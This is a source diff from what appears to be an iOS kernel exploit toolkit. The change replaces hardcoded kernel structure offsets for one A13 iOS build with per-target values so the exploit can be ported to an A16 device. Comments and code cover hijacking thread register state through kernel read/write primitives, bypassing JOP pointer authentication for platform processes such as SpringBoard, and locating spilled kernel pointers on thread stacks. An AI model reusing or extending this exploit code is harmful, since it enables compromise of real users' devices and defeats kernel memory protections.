@@ -449,7 +449,7 @@ int frankiesl0p_rc_oracletest(void)
 // message, and catch the resulting fault on our exception port.
 // ---------------------------------------------------------------------------
 
-#define RC_OFF_THREAD_STATE_PTR 0x108   // struct thread -> arm_saved_state64
+#define RC_OFF_THREAD_STATE_PTR (gSystemInfo.kernelStruct.thread.saved_state)
 #define RC_OFF_STATE_PC         0x100
 #define RC_OFF_STATE_LR         0xf0
 #define RC_OFF_STATE_SP         0xf8
@@ -591,31 +591,35 @@ int frankiesl0p_rc_statetest(void)
 //     fault.  Finally the original state restores the thread.
 // ---------------------------------------------------------------------------
 
-// Live-verified offsets (24B156, A13).
-#define RC_TASK_THREADS         0x50    // task.threads queue head (next at +0x50)
-#define RC_TASK_ITK_SPACE       0x310
-#define RC_TASK_EXC_GUARD       0x5ec   // task_exc_guard (32-bit)
-#define RC_PROC_NAME            0x55c
-#define RC_THREAD_CHAIN         0x3f8   // thread.task_threads.next
-#define RC_THREAD_T_TRO         0x408
-#define RC_THREAD_MUTEX_DATA    0x430   // thread.ast(0x424)+4 = mutex, state.data at +8
-#define RC_THREAD_CTID          0x4d8   // ctid: unlock fast path reads current_thread+0x4d8 as owner
-#define RC_TRO_PROC             0x18
-#define RC_TRO_TASK             0x28
-#define RC_TRO_EXC_ACTIONS      0x30
-#define RC_THREAD_SAVED_STATE   0x108
-#define RC_STATE_PC             0x100
+// Per-target offsets populated by rc_compat_init() (rc_compat.m).  The
+// original live-verified layout is iPhone12,8 / 24B156 (A13); the candidate
+// static layout for iPhone15,4 / 24A446 (A16) replaces the thread/machine
+// offsets (+8), ctid (+16), task tail (+40) and the lck_mtx_lock return site.
+#define RC_TASK_THREADS         (gSystemInfo.kernelStruct.task.threads)
+#define RC_TASK_ITK_SPACE       (gSystemInfo.kernelStruct.task.itk_space)
+#define RC_TASK_EXC_GUARD       (gSystemInfo.kernelStruct.task.exc_guard)
+#define RC_PROC_NAME            (gSystemInfo.kernelStruct.proc.name)
+#define RC_THREAD_CHAIN         (gSystemInfo.kernelStruct.thread.chain)
+#define RC_THREAD_T_TRO         (gSystemInfo.kernelStruct.thread.t_tro)
+#define RC_THREAD_MUTEX_DATA    (gSystemInfo.kernelStruct.thread.mutex_data)
+#define RC_THREAD_CTID          (gSystemInfo.kernelStruct.thread.ctid)
+#define RC_TRO_PROC             (gSystemInfo.kernelStruct.tro.proc)
+#define RC_TRO_TASK             (gSystemInfo.kernelStruct.tro.task)
+#define RC_TRO_EXC_ACTIONS      (gSystemInfo.kernelStruct.tro.exc_actions)
+#define RC_THREAD_SAVED_STATE   (gSystemInfo.kernelStruct.thread.saved_state)
+#define RC_THREAD_KSTACKPTR     (gSystemInfo.kernelStruct.thread.kstackptr)
+#define RC_STATE_PC             0x100   // arm_saved_state64 layout (all arm64e builds)
 #define RC_STATE_LR             0xf0
 #define RC_STATE_SP             0xf8
 #define RC_STATE_FLAGS          0x10c
-#define RC_THREAD_AST           0x424   // statically verified in ast_taken
-#define RC_CPU_DATA_P           0x1b0   // thread.machine.cpuDatap
-#define RC_CPU_ACTIVE_THREAD    0x30    // cpu_data.active_thread
-#define RC_CPU_PENDING_AST      0x4c    // cpu_data.cpu_pending_ast
-#define RC_THREAD_EXC_OSREASON  0x3a8
-#define RC_THREAD_EXC_TYPE      0x3ac
-#define RC_THREAD_EXC_CODE      0x3b0
-#define RC_THREAD_EXC_SUBCODE   0x3b8
+#define RC_THREAD_AST           (gSystemInfo.kernelStruct.thread.ast)
+#define RC_CPU_DATA_P           (gSystemInfo.kernelStruct.thread.cpu_data_p)
+#define RC_CPU_ACTIVE_THREAD    (gSystemInfo.kernelStruct.cpu.active_thread)
+#define RC_CPU_PENDING_AST      (gSystemInfo.kernelStruct.cpu.pending_ast)
+#define RC_THREAD_EXC_OSREASON  (gSystemInfo.kernelStruct.thread.exc_osreason)
+#define RC_THREAD_EXC_TYPE      (gSystemInfo.kernelStruct.thread.exc_type)
+#define RC_THREAD_EXC_CODE      (gSystemInfo.kernelStruct.thread.exc_code)
+#define RC_THREAD_EXC_SUBCODE   (gSystemInfo.kernelStruct.thread.exc_subcode)
 // 24B156 machine_thread starts at thread+0x100.  machine_thread_create
 // (static 0xa2df4b4 / 0xa2df4e4) zeroes arm_machine_flags and stores 1 when
 // task->disable_user_jop (task+0x358) is set, so in this build
@@ -625,7 +629,7 @@ int frankiesl0p_rc_statetest(void)
 // return and exception-reply states are applied without authenticating
 // pc/lr with the target's process JOP key -- required for platform tasks
 // such as SpringBoard, whose key a userland signer cannot reproduce.
-#define RC_THREAD_MACHINE_FLAGS 0x100
+#define RC_THREAD_MACHINE_FLAGS (gSystemInfo.kernelStruct.thread.machine_flags)
 #define RC_ARM_MACHINE_THREAD_DISABLE_USER_JOP 0x1
 // thread->options (uint16_t at thread+0xc8; verified in 24B156
 // thread_set_state_internal as `ldrsh w8,[x19,#0xc8]; tbz w8,#0x1f`).
@@ -637,7 +641,7 @@ int frankiesl0p_rc_statetest(void)
 // parked target before each reply is the sanctioned fast path the kernel
 // itself takes for same-task handlers.  It is a bit-CLEAR, so it needs the
 // exact zero store, not the max carrier.
-#define RC_THREAD_OPTIONS 0xc8
+#define RC_THREAD_OPTIONS (gSystemInfo.kernelStruct.thread.options)
 #define RC_TH_IN_MACH_EXCEPTION 0x8000
 
 #define RC_AST_MACH_EXCEPTION       0x1000
@@ -929,7 +933,7 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
     if (!rc_kptr_ok(thread)) return 0;
     uint64_t rawv = 0;
     for (int attempt = 0; attempt < 80; attempt++) {
-        rawv = rc64_fast(thread + 0x150);
+        rawv = rc64_fast(thread + RC_THREAD_KSTACKPTR);
         if (rawv) break;
         usleep(25000);
     }
@@ -958,8 +962,8 @@ static uint64_t rc_stack_saved_state(uint64_t thread)
 // register slot in the context-saved state carries the callee's value, not
 // tro.  The frame is found by its saved return address; with
 // fp = sp+0x60 the spill sits at fp-0x48.
-#define RC_LR_AFTER_MTX_LOCK 0xfffffff00a16538cULL
-#define RC_MTX_X27_SPILL_FROM_FP (-0x48)
+#define RC_LR_AFTER_MTX_LOCK (gSystemInfo.kernelStruct.lr_after_mtx_lock)
+#define RC_MTX_X27_SPILL_FROM_FP (-0x48)   // fp-0x48 spill, identical in both builds' lck_mtx_lock
 
 static uint64_t rc_find_spilled_tro(uint64_t kstack)
 {
